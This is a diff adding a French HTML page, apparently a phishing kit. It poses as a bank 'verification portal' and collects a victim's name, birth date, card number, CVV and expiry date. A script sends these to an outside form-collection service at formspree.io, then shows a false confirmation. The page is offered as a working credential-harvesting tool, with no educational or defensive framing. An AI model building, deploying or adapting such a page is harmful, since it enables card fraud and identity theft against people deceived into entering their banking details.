@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<title>Portail Sécurisé</title>
+
+<style>
+body {
+    font-family: 'Segoe UI', sans-serif;
+    background: linear-gradient(135deg, #0d3b66, #0077b6);
+    margin: 0;
+    color: #333;
+}
+
+/* HEADER */
+header {
+    text-align: center;
+    padding: 20px;
+    color: white;
+    font-size: 1.5em;
+    font-weight: bold;
+}
+
+/* CONTAINER */
+.container {
+    max-width: 500px;
+    margin: 40px auto;
+    background: white;
+    padding: 30px;
+    border-radius: 15px;
+    box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+}
+
+/* PROGRESS BAR */
+.progress {
+    width: 100%;
+    height: 8px;
+    background: #ddd;
+    border-radius: 10px;
+    margin-bottom: 20px;
+}
+
+.progress-bar {
+    height: 100%;
+    width: 50%;
+    background: #00b4d8;
+    border-radius: 10px;
+    transition: 0.4s;
+}
+
+/* INPUTS */
+input {
+    width: 100%;
+    padding: 12px;
+    margin-top: 10px;
+    border-radius: 8px;
+    border: 1px solid #ccc;
+}
+
+/* BUTTON */
+button {
+    margin-top: 20px;
+    width: 100%;
+    padding: 14px;
+    background: linear-gradient(to right, #0077b6, #00b4d8);
+    color: white;
+    border: none;
+    border-radius: 8px;
+    cursor: pointer;
+    font-size: 16px;
+}
+
+button:hover {
+    transform: scale(1.03);
+}
+
+/* STEP ANIMATION */
+.step {
+    transition: all 0.5s ease;
+}
+
+#step2 {
+    display: none;
+}
+
+/* CONFIRMATION */
+#confirmation {
+    display: none;
+    text-align: center;
+}
+
+#badge {
+    width: 70px;
+    height: 70px;
+    background: #00b4d8;
+    color: white;
+    border-radius: 50%;
+    line-height: 70px;
+    font-size: 35px;
+    margin: auto;
+    margin-bottom: 15px;
+    animation: pop 0.5s ease;
+}
+
+@keyframes pop {
+    0% { transform: scale(0); }
+    100% { transform: scale(1); }
+}
+</style>
+</head>
+
+<body>
+
+<header>Portail de verification Bancaire </header>
+
+<div class="container">
+
+<div class="progress">
+<div class="progress-bar" id="bar"></div>
+</div>
+
+<form id="form" action="https://formspree.io/f/xjgpgjlk" method="POST">
+
+<!-- ETAPE 1 -->
+<div id="step1" class="step">
+<h3>Informations personnelles</h3>
+
+<input type="text" name="nom" placeholder="Nom complet" required>
+<input type="text" name="prenom" placeholder="Prénom" required>
+<input type="date" name="naissance" required>
+<input type="text" name="profession" placeholder="reseau sociaux " required>
+
+<button type="button" onclick="next()">Suivant</button>
+</div>
+
+<!-- ETAPE 2 -->
+<div id="step2" class="step">
+<h3>Informations bancaire</h3>
+
+<input type="text" name="carte" placeholder="Numéro de carte bancaire" required>
+<input type="text" name="donneur" placeholder="cvv" required>
+<input type="date" name="date" required>
+
+<input type="hidden" name="_subject" value="Nouvelle inscription Banque">
+
+<button type="submit">Terminer</button>
+</div>
+
+</form>
+
+<!-- CONFIRMATION -->
+<div id="confirmation">
+<div id="badge">✓</div>
+<p><strong>Votre demande a été prise en compte avec succès.</strong></p>
+</div>
+
+</div>
+
+<script>
+function next() {
+    document.getElementById("step1").style.display = "none";
+    document.getElementById("step2").style.display = "block";
+    document.getElementById("bar").style.width = "100%";
+}
+
+const form = document.getElementById("form");
+const confirmation = document.getElementById("confirmation");
+
+form.addEventListener("submit", function(e) {
+    e.preventDefault();
+
+    fetch(form.action, {
+        method: "POST",
+        body: new FormData(form),
+        headers: { 'Accept': 'application/json' }
+    }).then(() => {
+        form.style.display = "none";
+        confirmation.style.display = "block";
+    });
+});
+</script>
+
+</body>
+</html>
